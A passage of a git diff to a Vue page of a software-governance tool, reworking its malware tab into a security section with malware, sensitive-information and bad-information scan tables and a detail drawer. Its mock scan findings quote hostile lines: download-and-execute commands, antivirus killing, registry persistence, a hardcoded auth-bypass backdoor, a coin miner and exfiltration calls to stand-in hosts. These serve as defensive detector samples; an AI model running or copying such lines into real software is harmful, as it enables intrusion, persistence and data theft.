@@ -9,40 +9,25 @@
       <div class="hero-body">
         <div class="hero-lead">
           <h1 class="hero-title">{{ displayPkg.name || '软件名称' }}</h1>
-          <div class="hero-meta-strip">
-            <div class="hero-meta-cell">
-              <span class="hero-meta-k">版本</span>
-              <span class="hero-meta-v hero-meta-v--ver">v{{ displayPkg.version || '—' }}</span>
-            </div>
-            <span class="hero-meta-divider" />
-            <div class="hero-meta-cell">
-              <span class="hero-meta-k">漏洞</span>
-              <span class="hero-meta-v hero-meta-v--vuln-line">
-                <span v-if="!displayPkg.vulnCount && displayPkg.vulnCount !== 0" class="hero-vuln-empty">—</span>
-                <span v-else-if="displayPkg.vulnCount === 0" class="hero-vuln-empty">无已知漏洞</span>
-                <span v-else class="hero-vuln-num--high">{{ displayPkg.vulnCount }}</span>
-              </span>
-            </div>
-            <span class="hero-meta-divider" />
-            <div class="hero-meta-cell">
-              <span class="hero-meta-k">语言</span>
-              <span class="hero-meta-v hero-meta-v--lang">{{ displayPkg.language || '—' }}</span>
-            </div>
-            <span class="hero-meta-divider" />
-            <div class="hero-meta-cell">
-              <span class="hero-meta-k">许可证</span>
-              <span class="hero-meta-v hero-meta-v--lic">{{ displayPkg.license?.names?.[0] || '—' }}</span>
-            </div>
+          <div class="hero-tag-row">
+            <span class="hero-tag"><em>版本：</em>{{ displayPkg.version || '—' }}</span>
+            <span class="hero-tag"><em>集成风险：</em>{{ licRiskLevel }}</span>
+            <span class="hero-tag"><em>数据来源：</em>HUAWEI</span>
+            <span class="hero-tag">成熟期</span>
+            <span class="hero-tag hero-tag--vuln">
+              <em>漏洞数</em>
+              <span class="hero-tag-count">2</span>
+            </span>
           </div>
         </div>
         <div class="hero-actions">
           <button type="button" class="btn btn-ghost" :disabled="!displayPkg.name">订阅 ▾</button>
-          <button type="button" class="btn btn-primary" :disabled="!displayPkg.name">下载</button>
+          <button type="button" class="btn btn-primary btn-brand" :disabled="!displayPkg.name">下载</button>
           <button
             v-if="govItem"
             type="button"
             class="btn"
-            :class="checkOpen ? 'btn-ghost' : 'btn-primary'"
+            :class="checkOpen ? 'btn-ghost' : 'btn-primary btn-brand'"
             @click="toggleCheck"
           >{{ checkOpen ? '收起基线核查' : '展开基线核查' }}</button>
         </div>
@@ -365,65 +350,132 @@
     </div>
 
     <!-- ====== 恶意代码 Tab ====== -->
-    <div v-show="activeTab === 'malware'" class="tab-panel">
+    <div v-show="activeTab === 'safety'" class="tab-panel">
+      <div class="security-subtabs" role="tablist" aria-label="安全检测类型">
+        <button type="button" :class="{ 'is-active': activeSecurityTab === 'malware' }" @click="setSecurityTab('malware')">恶意代码</button>
+        <button type="button" :class="{ 'is-active': activeSecurityTab === 'sensitive' }" @click="setSecurityTab('sensitive')">敏感信息</button>
+        <button type="button" :class="{ 'is-active': activeSecurityTab === 'bad-info' }" @click="setSecurityTab('bad-info')">不良信息</button>
+      </div>
+
+      <div v-show="activeSecurityTab === 'malware'" class="security-subpanel">
       <div class="card-grid-2col">
-        <!-- 检测概览 -->
-        <div class="info-card-fill">
-          <div class="card-header">
-            <span class="card-header-ico">▣</span>
-            <span class="card-title">检测概览</span>
-            <span class="card-badge">共 {{ malwareData.total }} 个文件</span>
-          </div>
-          <div class="stat-grid-4">
-            <div class="stat-card stat-card--crit"><span class="stat-val">{{ malwareData.malicious }}</span><span class="stat-lbl">恶意</span></div>
-            <div class="stat-card stat-card--high"><span class="stat-val">{{ malwareData.suspicious }}</span><span class="stat-lbl">可疑</span></div>
-            <div class="stat-card stat-card--accent"><span class="stat-val">{{ malwareData.clean }}</span><span class="stat-lbl">正常</span></div>
-            <div class="stat-card stat-card--accent"><span class="stat-val">{{ malwareData.total }}</span><span class="stat-lbl">检测文件</span></div>
-          </div>
-          <!-- 检测进度 -->
-          <div class="mal-progress" v-if="malwareData.total > 0">
-            <div class="mal-progress-track">
-              <div class="mal-progress-fill" :style="{ width: malwareCleanRate + '%' }"></div>
-            </div>
-            <span class="mal-progress-text">正常率 {{ malwareCleanRate }}%</span>
-          </div>
-        </div>
-        <!-- 检测引擎 -->
-        <div class="info-card-fill">
-          <div class="card-header">
-            <span class="card-header-ico">▣</span>
-            <span class="card-title">检测引擎</span>
-            <span class="card-badge">{{ malwareEngines.length }} 个</span>
-          </div>
-          <div class="mal-engine-list">
-            <div class="mal-engine-row" v-for="e in malwareEngines" :key="e.name">
-              <span class="mal-engine-name">{{ e.name }}</span>
-              <span class="mal-engine-status" :class="'mal-st--' + e.status">{{ e.statusLabel }}</span>
-            </div>
-          </div>
-        </div>
         <!-- 检测结果列表 (全宽) -->
-        <div class="info-card-fill info-card-fill--wide" v-if="malwareList.length">
-          <div class="card-header">
-            <span class="card-header-ico">☰</span>
-            <span class="card-title">检测结果</span>
-            <span class="card-badge">{{ malwareList.length }} 条告警</span>
+        <div class="info-card-fill info-card-fill--wide">
+          <div class="card-header security-card-header">
+            <span class="card-title">恶意代码扫描</span>
+            <input
+              v-model="malwareFilters.keyword"
+              type="search"
+              class="security-file-search"
+              placeholder="请输入文件名称进行搜索"
+              aria-label="搜索恶意代码文件"
+            />
           </div>
-          <div class="mal-list-item" v-for="m in malwareList" :key="m.id">
-            <span class="mal-level" :class="'mal-level--' + m.level">{{ m.levelLabel }}</span>
-            <span class="mal-file mono-text">{{ m.file }}</span>
-            <span class="mal-type">{{ m.type }}</span>
-            <span class="mal-desc">{{ m.desc }}</span>
+          <div class="security-filter-row security-filter-row--malware">
+            <select v-model="malwareFilters.category" aria-label="筛选缺陷类型"><option value="">全部缺陷类型</option><option v-for="v in malwareFilterOptions.category" :key="v">{{ v }}</option></select>
+            <select v-model="malwareFilters.type" aria-label="筛选恶意类型"><option value="">全部恶意类型</option><option v-for="v in malwareFilterOptions.type" :key="v">{{ v }}</option></select>
+            <select v-model="malwareFilters.severity" aria-label="筛选威胁等级"><option value="">全部威胁等级</option><option v-for="v in malwareFilterOptions.severity" :key="v">{{ v }}</option></select>
+            <select v-model="malwareFilters.confidence" aria-label="筛选置信度"><option value="">全部置信度</option><option v-for="v in malwareFilterOptions.confidence" :key="v">{{ v }}</option></select>
+            <button type="button" class="security-reset" @click="resetMalwareFilters">重置</button>
           </div>
+          <div class="security-table-wrap">
+            <table class="security-table">
+              <thead><tr><th>文件名称</th><th>缺陷类型</th><th>恶意类型</th><th>恶意类型小类</th><th>威胁等级</th><th>置信度</th><th>检测结果</th></tr></thead>
+              <tbody>
+                <tr v-for="m in pagedMalwareList" :key="m.id" @click="openSecurityDetail(m, 'malware')">
+                  <td><button type="button" class="security-file-link" @click.stop="openSecurityDetail(m, 'malware')">{{ m.fileName }}</button></td>
+                  <td>{{ m.category }}</td><td>{{ m.type }}</td><td>{{ m.subtype }}</td>
+                  <td><span class="security-severity" :class="'is-' + m.severityKey">{{ m.severity }}</span></td>
+                  <td><span class="security-confidence" :class="'is-' + m.confidenceKey">{{ m.confidence }}</span></td>
+                  <td>{{ m.result }}</td>
+                </tr>
+                <tr v-if="!pagedMalwareList.length"><td colspan="7" class="security-empty">暂无匹配的恶意代码记录</td></tr>
+              </tbody>
+            </table>
+          </div>
+          <div class="security-pager"><span>共 {{ filteredMalwareList.length }} 条</span><div><button type="button" :disabled="malwarePage <= 1" @click="malwarePage--">‹</button><span>{{ malwarePage }} / {{ malwareTotalPages }}</span><button type="button" :disabled="malwarePage >= malwareTotalPages" @click="malwarePage++">›</button><select v-model.number="malwarePageSize"><option :value="10">10条/页</option><option :value="20">20条/页</option></select></div></div>
         </div>
-        <!-- 无告警占位 -->
-        <div class="info-card-fill info-card-fill--wide" v-else>
-          <div class="card-header">
-            <span class="card-header-ico">☰</span>
-            <span class="card-title">检测结果</span>
+      </div>
+      </div>
+
+      <div v-show="activeSecurityTab === 'sensitive'" class="security-subpanel">
+        <section class="info-card-fill info-card-fill--wide security-list-card">
+          <div class="card-header security-card-header">
+            <span class="card-title">敏感信息扫描</span>
+            <input
+              v-model="sensitiveFilters.keyword"
+              type="search"
+              class="security-file-search"
+              placeholder="请输入文件名称进行搜索"
+              aria-label="搜索敏感信息文件"
+            />
           </div>
-          <div class="mal-empty">未发现恶意代码告警，检测结果全部正常</div>
-        </div>
+          <div class="security-filter-row security-filter-row--sensitive">
+            <select v-model="sensitiveFilters.category" aria-label="筛选缺陷类型"><option value="">全部缺陷类型</option><option v-for="v in sensitiveFilterOptions.category" :key="v">{{ v }}</option></select>
+            <select v-model="sensitiveFilters.type" aria-label="筛选敏感类型"><option value="">全部敏感类型</option><option v-for="v in sensitiveFilterOptions.type" :key="v">{{ v }}</option></select>
+            <select v-model="sensitiveFilters.severity" aria-label="筛选威胁等级"><option value="">全部威胁等级</option><option v-for="v in sensitiveFilterOptions.severity" :key="v">{{ v }}</option></select>
+            <select v-model="sensitiveFilters.confidence" aria-label="筛选置信度"><option value="">全部置信度</option><option v-for="v in sensitiveFilterOptions.confidence" :key="v">{{ v }}</option></select>
+            <button type="button" class="security-reset" @click="resetSensitiveFilters">重置</button>
+          </div>
+          <div class="security-table-wrap">
+            <table class="security-table">
+              <thead><tr><th>文件名称</th><th>缺陷类型</th><th>敏感类型</th><th>敏感类型小类</th><th>威胁等级</th><th>置信度</th><th>检测结果</th></tr></thead>
+              <tbody>
+                <tr v-for="s in pagedSensitiveList" :key="s.id" @click="openSecurityDetail(s, 'sensitive')">
+                  <td><button type="button" class="security-file-link" @click.stop="openSecurityDetail(s, 'sensitive')">{{ s.fileName }}</button></td>
+                  <td>{{ s.category }}</td><td>{{ s.type }}</td><td>{{ s.subtype }}</td>
+                  <td><span class="security-severity" :class="'is-' + s.severityKey">{{ s.severity }}</span></td>
+                  <td><span class="security-confidence" :class="'is-' + s.confidenceKey">{{ s.confidence }}</span></td>
+                  <td>{{ s.result }}</td>
+                </tr>
+                <tr v-if="!pagedSensitiveList.length"><td colspan="7" class="security-empty">暂无匹配的敏感信息记录</td></tr>
+              </tbody>
+            </table>
+          </div>
+          <div class="security-pager"><span>共 {{ filteredSensitiveList.length }} 条</span><div><button type="button" :disabled="sensitivePage <= 1" @click="sensitivePage--">‹</button><span>{{ sensitivePage }} / {{ sensitiveTotalPages }}</span><button type="button" :disabled="sensitivePage >= sensitiveTotalPages" @click="sensitivePage++">›</button><select v-model.number="sensitivePageSize"><option :value="10">10条/页</option><option :value="20">20条/页</option></select></div></div>
+        </section>
+      </div>
+
+      <div v-show="activeSecurityTab === 'bad-info'" class="security-subpanel">
+        <section class="info-card-fill info-card-fill--wide security-list-card">
+          <div class="card-header security-card-header">
+            <span class="card-title">不良信息扫描</span>
+            <input
+              v-model="badInfoFilters.keyword"
+              type="search"
+              class="security-file-search"
+              placeholder="请输入文件名称进行搜索"
+              aria-label="搜索不良信息"
+            />
+          </div>
+          <div class="security-filter-row security-filter-row--bad">
+            <select v-model="badInfoFilters.violationClass" aria-label="筛选违规大类"><option value="">全部违规大类</option><option v-for="v in badInfoFilterOptions.violationClass" :key="v">{{ v }}</option></select>
+            <select v-model="badInfoFilters.subtype" aria-label="筛选违规子类"><option value="">全部违规子类</option><option v-for="v in badInfoFilterOptions.subtype" :key="v">{{ v }}</option></select>
+            <select v-model="badInfoFilters.confidence" aria-label="筛选置信度区间">
+              <option value="">全部置信度</option>
+              <option value="high">高（≥ 80%）</option>
+              <option value="mid">中（60% ~ 79%）</option>
+              <option value="low">低（< 60%）</option>
+            </select>
+            <button type="button" class="security-reset" @click="resetBadInfoFilters">重置</button>
+          </div>
+          <div class="security-table-wrap">
+            <table class="security-table security-table--bad">
+              <thead><tr><th>文件名</th><th>违规大类</th><th>违规子类</th><th>置信度</th><th>命中关键词</th></tr></thead>
+              <tbody>
+                <tr v-for="item in pagedBadInfoList" :key="item.id" @click="openSecurityDetail(item, 'bad-info')">
+                  <td><button type="button" class="security-file-link" @click.stop="openSecurityDetail(item, 'bad-info')">{{ item.fileName }}</button></td>
+                  <td>{{ item.violationClass }}</td>
+                  <td>{{ item.subtype }}</td>
+                  <td><span class="security-confidence" :class="'is-' + item.confidenceKey">{{ item.confidence }}%</span></td>
+                  <td :title="item.keyword">{{ item.ruleId }}</td>
+                </tr>
+                <tr v-if="!pagedBadInfoList.length"><td colspan="5" class="security-empty">暂无匹配的不良信息记录</td></tr>
+              </tbody>
+            </table>
+          </div>
+          <div class="security-pager"><span>共 {{ filteredBadInfoList.length }} 条</span><div><button type="button" :disabled="badInfoPage <= 1" @click="badInfoPage--">‹</button><span>{{ badInfoPage }} / {{ badInfoTotalPages }}</span><button type="button" :disabled="badInfoPage >= badInfoTotalPages" @click="badInfoPage++">›</button><select v-model.number="badInfoPageSize"><option :value="10">10条/页</option><option :value="20">20条/页</option></select></div></div>
+        </section>
       </div>
     </div>
 
@@ -794,6 +846,122 @@
 
   <!-- ====== 漏洞详情抽屉 ====== -->
   <Teleport to="body">
+    <div v-if="securityDetail" class="security-detail-overlay" @click.self="securityDetail = null">
+      <aside class="security-detail-drawer" role="dialog" aria-modal="true" :aria-label="securityDetailType === 'malware' ? '恶意代码详情' : securityDetailType === 'sensitive' ? '敏感信息详情' : '不良信息详情'">
+        <header class="security-detail-header">
+          <h3>{{ securityDetailType === 'malware' ? '恶意代码详情' : securityDetailType === 'sensitive' ? '敏感信息详情' : '不良信息详情' }}</h3>
+          <button type="button" aria-label="关闭详情" @click="securityDetail = null">×</button>
+        </header>
+        <div class="security-detail-body">
+          <section class="security-detail-section">
+            <h4>文件基本信息</h4>
+            <dl class="security-detail-meta security-detail-meta--plain">
+              <div>
+                <dt>文件名称</dt>
+                <dd>
+                  <span class="security-detail-text">{{ securityDetail.fileName || '—' }}</span>
+                  <button
+                    type="button"
+                    class="security-copy-btn"
+                    title="复制文件名称"
+                    @click="copyDetailText(securityDetail.fileName)"
+                  >
+                    <svg viewBox="0 0 16 16" width="14" height="14" aria-hidden="true"><path d="M5.5 2.5h5A1.5 1.5 0 0 1 12 4v7" fill="none" stroke="currentColor" stroke-width="1.2" /><rect x="2.5" y="4.5" width="7.5" height="8" rx="1.5" fill="none" stroke="currentColor" stroke-width="1.2" /></svg>
+                  </button>
+                </dd>
+              </div>
+              <div>
+                <dt>{{ securityDetailType === 'bad-info' ? '文件路径' : '文件位置' }}</dt>
+                <dd>
+                  <span class="security-detail-text" :title="securityDetail.filePath">{{ securityDetail.filePath || '—' }}</span>
+                  <button
+                    type="button"
+                    class="security-copy-btn"
+                    title="复制文件路径"
+                    @click="copyDetailText(securityDetail.filePath)"
+                  >
+                    <svg viewBox="0 0 16 16" width="14" height="14" aria-hidden="true"><path d="M5.5 2.5h5A1.5 1.5 0 0 1 12 4v7" fill="none" stroke="currentColor" stroke-width="1.2" /><rect x="2.5" y="4.5" width="7.5" height="8" rx="1.5" fill="none" stroke="currentColor" stroke-width="1.2" /></svg>
+                  </button>
+                </dd>
+              </div>
+              <div v-if="securityDetailType === 'bad-info'">
+                <dt>行号</dt>
+                <dd><span class="security-detail-text">{{ securityDetail.location || '—' }}</span></dd>
+              </div>
+            </dl>
+          </section>
+          <section v-if="securityDetailType === 'malware'" class="security-detail-section">
+            <h4>威胁内容</h4>
+            <table class="security-detail-table">
+              <thead><tr><th>检测结果</th></tr></thead>
+              <tbody><tr><td>{{ securityDetail.threatContent || '—' }}</td></tr></tbody>
+            </table>
+          </section>
+          <section v-if="securityDetailType === 'sensitive'" class="security-detail-section">
+            <h4>检测结果</h4>
+            <table class="sd-trace-table sd-trace-table--head">
+              <colgroup><col class="sd-col-file" /><col class="sd-col-line" /><col class="sd-col-desc" /></colgroup>
+              <thead><tr><th>文件名</th><th>行号</th><th>跟踪节点描述</th></tr></thead>
+            </table>
+            <div class="sd-trace-scroll">
+              <table class="sd-trace-table">
+                <colgroup><col class="sd-col-file" /><col class="sd-col-line" /><col class="sd-col-desc" /></colgroup>
+                <tbody>
+                  <tr
+                    v-for="trace in SENSITIVE_TRACES"
+                    :key="`${trace.fileName}-${trace.line}-${trace.desc}`"
+                    :class="{ 'is-active': activeFileName === trace.fileName && activeTraceLine === trace.line }"
+                    @click="focusTraceLine(trace)"
+                  >
+                    <td>{{ trace.fileName }}</td>
+                    <td>{{ trace.line }}</td>
+                    <td>{{ trace.desc }}</td>
+                  </tr>
+                </tbody>
+              </table>
+            </div>
+          </section>
+          <section v-if="securityDetailType === 'bad-info'" class="security-detail-section">
+            <h4>代码片段</h4>
+            <div class="bad-info-code">
+              <div v-for="line in securityDetail.codeLines" :key="line.number" class="bad-info-code-line">
+                <span class="bad-info-line-number">{{ line.number }}</span>
+                <code><template v-for="(part, index) in line.parts" :key="index"><mark v-if="part.hit">{{ part.text }}</mark><template v-else>{{ part.text }}</template></template></code>
+              </div>
+            </div>
+          </section>
+          <section v-if="securityDetailType === 'bad-info'" class="security-detail-section">
+            <h4>处置建议</h4>
+            <div class="security-detail-advice">{{ securityDetail.advice || '—' }}</div>
+          </section>
+          <section v-if="securityDetailType === 'sensitive'" class="security-detail-section">
+            <h4>代码文件</h4>
+            <div class="sd-file-name">{{ activeFileName }}</div>
+            <div class="sd-code-box">
+              <div
+                v-for="line in activeFileLines"
+                :key="`${activeFileName}-${line.number}`"
+                :class="['sd-code-line', { 'is-hit': activeTraceLine === line.number }]"
+                :ref="(el) => setCodeLineRef(line.number, el)"
+              >
+                <span class="sd-code-num">{{ line.number }}</span>
+                <code v-html="codeHtmlOf(line)"></code>
+              </div>
+            </div>
+          </section>
+          <section v-if="securityDetailType === 'malware'" class="security-detail-section">
+            <h4>关键日志</h4>
+            <div v-if="securityDetail.matchedRules?.length" class="security-detail-log">
+              <pre>{{ logTextOf(securityDetail.matchedRules) }}</pre>
+            </div>
+            <p v-else class="security-detail-empty">暂无命中日志</p>
+          </section>
+        </div>
+      </aside>
+    </div>
+  </Teleport>
+
+  <Teleport to="body">
     <div v-if="vulnDetail" class="vd-overlay" @click.self="vulnDetail = null">
       <div class="vd-drawer">
         <div class="vd-drawer-hd">
@@ -931,7 +1099,7 @@
 </template>
 
 <script setup>
-import { ref, computed, onMounted, watch, nextTick } from 'vue'
+import { ref, reactive, computed, onMounted, watch, nextTick } from 'vue'
 import { useRoute, useRouter } from 'vue-router'
 import BaselineCheckSidebar from '../admin/governance-latest/components/BaselineCheckSidebar.vue'
 import { softwareList } from '../admin/governance-latest/data/governanceStore.js'
@@ -1054,18 +1222,24 @@ const displayPkg = computed(() => {
 const tabs = computed(() => [
   { key: 'intro', label: '版本信息' },
   { key: 'deps', label: '依赖关系' },
-  { key: 'vuln', label: `漏洞信息 (${vulnList.value.length})` },
-  { key: 'malware', label: '恶意代码' },
+  { key: 'vuln', label: '漏洞信息' },
+  { key: 'safety', label: '安全合规' },
   { key: 'sbom', label: '软件物料清单' },
   { key: 'contrib', label: '贡献者信息' },
   { key: 'license', label: '许可证信息' },
 ])
 const activeTab = ref('intro')
-const allowedTabs = ['intro', 'deps', 'vuln', 'malware', 'sbom', 'contrib', 'license']
+const activeSecurityTab = ref('malware')
+const allowedTabs = ['intro', 'deps', 'vuln', 'safety', 'malware', 'sbom', 'contrib', 'license']
 
 function setTab(key) {
-  activeTab.value = key
-  router.replace({ query: { ...route.query, tab: key } })
+  const resolvedKey = key === 'malware' ? 'safety' : key
+  activeTab.value = resolvedKey
+  if (key === 'malware') activeSecurityTab.value = 'malware'
+  router.replace({ query: { ...route.query, tab: resolvedKey } })
+}
+function setSecurityTab(key) {
+  activeSecurityTab.value = key
 }
 function goToVersionIntro(row) {
   router.push({ name: 'software-detail', query: { tab: 'intro', v: row.version } })
@@ -1117,7 +1291,10 @@ async function copyCode(text) {
 onMounted(() => {
   const t = route.query.tab
   const tStr = Array.isArray(t) ? t[0] : t
-  if (tStr && allowedTabs.includes(String(tStr))) activeTab.value = String(tStr)
+  if (tStr && allowedTabs.includes(String(tStr))) {
+    activeTab.value = String(tStr) === 'malware' ? 'safety' : String(tStr)
+    if (String(tStr) === 'malware') activeSecurityTab.value = 'malware'
+  }
   // 兼容旧链接：0Day 原先是漏洞 Tab 内的二级切换（?vsub=zeroday），
   // 现已是独立顶层页签，这里把老链接平滑映射过去，避免停留在一个不存在的位置。
   const s = route.query.vsub
@@ -1893,11 +2070,389 @@ const malwareEngines = [
   { name: '恶意 URL 情报', status: 'ok', statusLabel: '正常' },
 ]
 const malwareList = [
-  { id: 1, file: 'lib/jndi-exploit-2.0.jar', level: 'malicious', levelLabel: '恶意', type: '远程代码执行', desc: '检测到 JNDI 注入利用链特征（log4shell 变种）' },
-  { id: 2, file: 'src/main/resources/app.properties', level: 'suspicious', levelLabel: '可疑', type: '硬编码密钥', desc: '发现疑似硬编码的加密密钥或口令' },
-  { id: 3, file: 'bin/updater.sh', level: 'suspicious', levelLabel: '可疑', type: '外联下载', desc: '脚本中存在下载并执行外部程序的指令' },
-  { id: 4, file: 'conf/logback.xml', level: 'suspicious', levelLabel: '可疑', type: '可疑配置', desc: '配置中包含回连地址（C2 特征）' },
+  { id: 1, fileName: 'lib/jndi-exploit-2.0.jar', filePath: 'src/main/java/org/apache/logging/JndiLookup.java', category: '安全缺陷', type: '恶意行为', subtype: '远程命令执行', severity: '高危', severityKey: 'high', confidence: '高', confidenceKey: 'high', result: '疑似存在【远程命令执行】问题', threatContent: '检测到 JNDI 注入利用链特征（Log4Shell 变种），可能导致远程代码执行。', matchedRules: [
+    { name: 'Rule_JNDI_Lookup', lines: ['line[27]: 命中 JNDI Lookup 调用', 'line[150]: 检测到外部命名服务访问特征'] },
+    { name: 'Rule_D_HTTP_HttpURLConnection', lines: ['line[27]: import java.net.URLConnection;', 'line[150]: this.addURL(new URL(address.trim()));', 'line[381]: readStream(pingProcess.getInputStream(), false);', 'line[401]: while ((inputLine = reader.readLine()) != null) {', 'line[418]: URLConnection connection = url.openConnection();', 'line[420]: InputStream is = connection.getInputStream();'] },
+    { name: 'Rule_E_ProcessBuilder', lines: ['line[285]: component.start();', 'line[379]: Process pingProcess = processBuilder.start();', 'line[392]: ProcessBuilder builder = new ProcessBuilder(command.split(" "));'] },
+  ] },
+  { id: 2, fileName: 'app.properties', filePath: 'src/main/resources/app.properties', category: '安全缺陷', type: '恶意行为', subtype: '敏感信息外发', severity: '高危', severityKey: 'high', confidence: '高', confidenceKey: 'high', result: '疑似存在【敏感信息外发】问题', threatContent: '发现疑似硬编码的加密密钥或口令，并存在外发调用链。', matchedRules: [
+    { name: 'Rule_Hardcoded_Credential', lines: ['line[42]: access.secret = "b3JkZXItc2VjcmV0LTIwMjQ="', 'line[44]: access.secret = ${ACCESS_SECRET:default}', 'line[47]: 默认值兜底导致生产环境沿用内置密钥'] },
+    { name: 'Rule_Outbound_Http', lines: ['line[96]: URL target = new URL(endpoint);', 'line[98]: connection.setRequestProperty("Authorization", token);', 'line[103]: OutputStream os = connection.getOutputStream();', 'line[104]: os.write(payload.getBytes(StandardCharsets.UTF_8));'] },
+    { name: 'Rule_Dns_Exfil', lines: ['line[121]: InetAddress.getByName(host + "." + encoded);', 'line[123]: 域名由本地拼接生成，存在 DNS 外带风险'] },
+  ] },
+  { id: 3, fileName: 'updater.sh', filePath: 'bin/updater.sh', category: '安全缺陷', type: '恶意行为', subtype: '恶意命令执行', severity: '中危', severityKey: 'medium', confidence: '低', confidenceKey: 'low', result: '疑似存在【恶意命令执行】问题', threatContent: '脚本中存在下载并执行外部程序的指令，建议核对下载源及执行参数。', matchedRules: [
+    { name: 'Rule_Download_Execute', lines: ['line[285]: curl -sSL http://mirror.example.com/upd.tar.gz -o /tmp/upd.tar.gz', 'line[291]: tar -xzf /tmp/upd.tar.gz -C /tmp/upd', 'line[301]: sh /tmp/upd/install.sh --silent'] },
+    { name: 'Rule_No_Checksum', lines: ['line[289]: 未发现 sha256sum 校验步骤', 'line[295]: 未校验下载包签名'] },
+    { name: 'Rule_Privilege_Escalation', lines: ['line[305]: sudo chmod 4755 /tmp/upd/bin/upd', 'line[306]: sudo cp /tmp/upd/bin/upd /usr/local/bin/'] },
+  ] },
+  { id: 4, fileName: 'logback.xml', filePath: 'conf/logback.xml', category: '安全缺陷', type: '恶意行为', subtype: '网络钓鱼', severity: '低危', severityKey: 'low', confidence: '高', confidenceKey: 'high', result: '疑似存在【可疑外联配置】问题', threatContent: '配置中包含回连地址（C2 特征），需要结合实际运行环境人工复核。', matchedRules: [
+    { name: 'Rule_Suspicious_Callback', lines: ['line[18]: <remoteHost>203.0.113.45</remoteHost>', 'line[19]: <port>8443</port>', 'line[21]: <ssl>false</ssl>'] },
+    { name: 'Rule_Log_Appender_Risk', lines: ['line[16]: <appender name="REMOTE" class="ch.qos.logback.classic.net.SocketAppender">', 'line[23]: <immediateFlush>true</immediateFlush>', 'line[25]: <includeCallerData>true</includeCallerData>'] },
+    { name: 'Rule_C2_Pattern', lines: ['line[28]: 回连域名不在项目白名单内', 'line[30]: 端口 8443 与常见远控端口特征匹配'] },
+  ] },
+  { id: 5, fileName: 'SessionFilter.java', filePath: 'src/main/java/com/example/SessionFilter.java', category: '安全缺陷', type: '恶意行为', subtype: '后门植入', severity: '高危', severityKey: 'high', confidence: '高', confidenceKey: 'high', result: '疑似存在【后门植入】问题', threatContent: '代码中存在固定口令绕过鉴权的分支，疑似人为植入的隐蔽入口。', matchedRules: [
+    { name: 'Rule_Hardcoded_Backdoor', lines: ['line[63]: if ("X-Auth-Token".equals(header) && "s3cr3t-backdoor".equals(value)) {', 'line[64]:   chain.doFilter(request, response);', 'line[65]:   return;'] },
+    { name: 'Rule_Auth_Bypass', lines: ['line[58]: String value = request.getHeader("X-Auth-Token");', 'line[61]: // 跳过常规鉴权链路', 'line[67]: SecurityContextHolder.clearContext();'] },
+    { name: 'Rule_Secret_Literal', lines: ['line[63]: 字符串常量命中后门口令特征', 'line[63]: 该口令未在配置中心登记'] },
+  ] },
+  { id: 6, fileName: 'install.bat', filePath: 'bin/install.bat', category: '安全缺陷', type: '恶意行为', subtype: '恶意软件分发', severity: '中危', severityKey: 'medium', confidence: '中', confidenceKey: 'medium', result: '疑似存在【恶意软件分发】问题', threatContent: '安装脚本从非官方地址下载并静默安装二进制包，缺少签名校验。', matchedRules: [
+    { name: 'Rule_Unverified_Binary', lines: ['line[12]: powershell -Command "Invoke-WebRequest http://cdn.example.net/setup.exe -OutFile %TEMP%\\setup.exe"', 'line[14]: start /wait %TEMP%\\setup.exe /S', 'line[15]: 未执行 signtool verify 校验'] },
+    { name: 'Rule_Silent_Install', lines: ['line[10]: @echo off', 'line[14]: /S 静默安装参数', 'line[16]: taskkill /f /im antivirus.exe'] },
+    { name: 'Rule_Persistence', lines: ['line[17]: reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater /d %TEMP%\\setup.exe', 'line[18]: 写入启动项实现持久化'] },
+  ] },
+  { id: 7, fileName: 'crypto-util.js', filePath: 'src/utils/crypto-util.js', category: '安全缺陷', type: '恶意行为', subtype: '加密劫持', severity: '中危', severityKey: 'medium', confidence: '低', confidenceKey: 'low', result: '疑似存在【加密劫持】问题', threatContent: '脚本加载了外部挖矿模块，需确认是否为业务需要的加密计算能力。', matchedRules: [
+    { name: 'Rule_Crypto_Miner', lines: ['line[9]: const CoinHive = require("coin-hive");', 'line[12]: const miner = new CoinHive.Anonymous(siteKey);', 'line[14]: miner.start();'] },
+    { name: 'Rule_Heavy_Cpu', lines: ['line[18]: miner.setNumThreads(navigator.hardwareConcurrency);', 'line[21]: requestIdleCallback(() => miner.start());', 'line[23]: 持续占用 CPU 且无业务返回'] },
+    { name: 'Rule_External_Dep', lines: ['line[9]: 引入非官方来源模块 coin-hive'] },
+  ] },
+  { id: 8, fileName: 'proxy.py', filePath: 'scripts/proxy.py', category: '安全缺陷', type: '恶意行为', subtype: '流量劫持', severity: '低危', severityKey: 'low', confidence: '中', confidenceKey: 'medium', result: '疑似存在【流量劫持】问题', threatContent: '代理脚本将请求转发到第三方地址并记录明文内容，建议人工复核。', matchedRules: [
+    { name: 'Rule_Traffic_Proxy', lines: ['line[31]: proxy_url = "http://203.0.113.77:8080"', 'line[34]: upstream = requests.get(proxy_url, timeout=5)', 'line[38]: requests.post(proxy_url + "/collect", data=body)'] },
+    { name: 'Rule_Plaintext_Log', lines: ['line[41]: open("proxy.log", "a").write(raw_body)', 'line[43]: logger.info("body=%s", raw_body)'] },
+    { name: 'Rule_External_Domain', lines: ['line[31]: 目标地址不在项目域名白名单内', 'line[36]: 代理链路未做 TLS 校验'] },
+  ] },
 ]
+
+const sensitiveList = [
+  { id: 1, fileName: 'malall.zip', filePath: 'src/main/resources/application.yml', category: '安全缺陷', type: '恶意行为', subtype: '敏感信息外发', severity: '高危', severityKey: 'high', confidence: '高', confidenceKey: 'high', result: '疑似存在【敏感信息外发】问题', threatContent: '代码将包含认证信息的请求参数发送至外部地址。', matchedRules: [
+    { name: 'Rule_Secret_Exfiltration', lines: ['line[82]: String body = "token=" + token + "&user=" + userId;', 'line[96]: HttpURLConnection conn = (HttpURLConnection) url.openConnection();', 'line[106]: conn.setRequestProperty("Host", "collect.example.net");'] },
+    { name: 'Rule_External_Host', lines: ['line[106]: 请求目标为非项目域名', 'line[109]: 域名未在出网白名单中'] },
+  ] },
+  { id: 2, fileName: 'malall.zip', filePath: 'src/main/java/com/example/CommandRunner.java', category: '安全缺陷', type: '恶意行为', subtype: '恶意命令执行', severity: '中危', severityKey: 'medium', confidence: '低', confidenceKey: 'low', result: '疑似存在【恶意命令执行】问题', threatContent: '命令参数可能由外部输入控制，存在命令执行风险。', matchedRules: [
+    { name: 'Rule_ProcessBuilder', lines: ['line[285]: ProcessBuilder pb = new ProcessBuilder(cmd.split(" "));', 'line[290]: pb.redirectErrorStream(true);', 'line[379]: Process process = pb.start();'] },
